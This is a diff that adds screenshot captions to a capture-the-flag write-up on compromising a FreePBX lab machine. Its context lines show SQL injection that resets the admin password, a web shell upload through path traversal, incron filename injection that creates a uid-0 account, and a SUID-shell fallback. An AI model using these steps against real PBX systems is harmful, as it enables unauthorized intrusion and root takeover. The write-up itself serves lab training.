@@ -85,6 +85,10 @@ Location: https://connected.htb/admin/
 load_version=16.0.40.7
 ```
 
+![Nmap full port scan, server banner, and FreePBX version](images/01_recon_ports.png)
+
+*Terminal: the three open ports, the CentOS 7 and PHP 7.4.16 server banner, and the FreePBX 16.0.40.7 asset version.*
+
 > **Note:** HTB issues a fresh address per deployment, so `10.129.245.100` is the address this run was performed against. Substitute your own instance value in every command below.
 
 The asset cache-buster in the page markup reports FreePBX `16.0.40.7`, which is a 16-branch release. Both port 80 and port 443 serve the same application, so I mapped the hostname and set variables for the rest of the run.
@@ -172,6 +176,10 @@ python3 sqli_confirm.py
 XPATH syntax error: '~freepbxuser@localhost~'::","file":"\/var\/www\/html\/admin\/libraries\/utility.functions.php","line":123}}
 ```
 
+![Ajax router referrer rejection and EXTRACTVALUE error leaking the database user](images/02_sqli_confirm.png)
+
+*Terminal: the router rejects a bare request with ajaxRequest declined - Referrer, then the brand probe surfaces freepbxuser@localhost through an EXTRACTVALUE error.*
+
 The error discloses the database account, `freepbxuser@localhost`, and confirms the parameter reaches the query with no authentication in front of it. The handler is an INSERT-select style model write, and the MySQL driver used by FreePBX accepts stacked statements, so the injection is not limited to a single SELECT. That opens the `ampusers` table, which holds the FreePBX administrator accounts. Enumerating its columns through the same error channel shows the credential column:
 
 ```text
@@ -236,6 +244,10 @@ printf 'Pwn3d2026!' | sha1sum
 a0b93c6b7b5962b0ccc7355a490a04d8c019192c  -
 ```
 
+![Stacked UPDATE response and SHA1 verification of the new password](images/03_sqli_reset.png)
+
+*Terminal: the stacked UPDATE returns a handler error while the read-back shows the new SHA1, which matches the sha1sum of the chosen password.*
+
 The administrator password has been replaced without ever authenticating.
 
 > **Note:** The third argument to the helper was unnecessary. The reset worked against the existing `admin` row, so the fallback INSERT of a fresh `pwnadmin` account was never needed. The column prefix `username,email,extension,passwo` matches the real table, so that path was available had the UPDATE matched nothing.
@@ -254,6 +266,10 @@ grep -c loginform login.html
 status=200
 0
 ```
+
+![Authenticated FreePBX console login with no login form returned](images/04_admin_login.png)
+
+*Terminal: the admin POST returns status=200 with zero occurrences of loginform in the response, confirming an authenticated session.*
 
 A `loginform` count of zero means the response is the authenticated interface rather than the sign-in page.
 
@@ -321,6 +337,10 @@ curl -sk --get --data-urlencode 'cmd=id' \
 uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)
 ```
 
+![Firmware upload traversal error and web shell running as asterisk](images/05_upload_webshell.png)
+
+*Terminal: the upload answers HTTP 500 while the traversal path appears verbatim in the error, and the dropped shell returns uid=999(asterisk).*
+
 A web shell as the `asterisk` account, which is the account the whole PBX runs under. The Endpoint Manager's self-reported version is easy to read from here for the record:
 
 ```bash
@@ -370,6 +390,10 @@ ws 'ls -ld /var/spool/asterisk/incron'
 drwxrwxr-x. 2 asterisk asterisk 6 Nov 30  2025 /var/spool/asterisk/incron
 ```
 
+![incron rules, spool directory permissions, and endpoint module version](images/06_incron_rules.png)
+
+*Terminal: the incron rule that runs sysadmin_manager for the spool directory, the directory's asterisk ownership, and the endpoint module version.*
+
 The directory is owned by `asterisk:asterisk` with group write, and the web shell already runs as `asterisk`, so any filename written there becomes the argument to a root-run program. That is the whole primitive, and the only question left is what `sysadmin_manager` does with the argument. It is a 209-line PHP script, deliberately left unencoded (its own header says so) to help security research.
 
 Tracing the argument handling:
@@ -390,6 +414,10 @@ ws 'grep -nE "preg_match|argv|system|exec" /usr/bin/sysadmin_manager'
 196:if (preg_match('/[`\'"$><&;]/', $params)) {
 197:    syslog(LOG_ERR, "Detected invalid char in params...");
 ```
+
+![sysadmin_manager parameter denylist and the running incron daemon](images/07_sysadmin_manager.png)
+
+*Terminal: the hook service's filename parser and its parameter denylist, which lists the backtick, quotes, the dollar sign, redirection, and the ampersand but not the pipe, alongside the root-run incron daemon.*
 
 The filename is parsed against `^([\w_]+)\.([\w-]+)(?:\.(.+))?$`, which splits it into a module, a hook, and an optional parameter list. So `core.logrotate.x` is read as module `core`, hook `logrotate`, params `x`. The script then checks that the module carries a valid GPG signature, that the signature is from a whitelisted key, and that the hook file's SHA256 matches the signature file, before it executes the hook.
 
@@ -459,6 +487,10 @@ ws 'id pwned'
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
+![uid-0 account created through the incron filename injection](images/08_uid0_user.png)
+
+*Terminal: the two trigger files create pwned with uid 0 and gid 0 and then set its password, confirmed by id.*
+
 > **Note:** A `grep pwned /etc/shadow` through the web shell returns nothing, because the shell runs as `asterisk` and cannot read `/etc/shadow`. The password write has to be confirmed from an account that can read the file, which is the next step.
 
 > **Tip:** If the trigger files had not fired, the documented fallback is the DAHDI path: append `cp /bin/bash /home/asterisk/rootbash` and `chmod 6777 /home/asterisk/rootbash` to `/etc/dahdi/init.conf`, then touch `/var/spool/asterisk/sysadmin/dahdi_restart` and run the copied SUID shell. It was not needed here, but the `dahdi_restart` rule in `/etc/incron.d` is the reason that path exists.
@@ -489,6 +521,10 @@ sshpass -p 'Pwn3d2026!' ssh -o StrictHostKeyChecking=no \
 pwned:$1$Sw7l//kk$mivn0Gt.kXT32D0tFZ96e.:20819:0:99999:7:::
 <USER_FLAG_REDACTED>
 ```
+
+![Root SSH session reading both flags](images/09_root_flags.png)
+
+*Terminal: the uid-0 account authenticates over SSH and reads the root and user flags, both redacted.*
 
 The `$1$` prefix on that hash is the crypt(3) MD5 scheme, and the account is a real root account rather than a shared session, so `id` reports `uid=0(root)` without any elevation step. Both flags are collected.
 
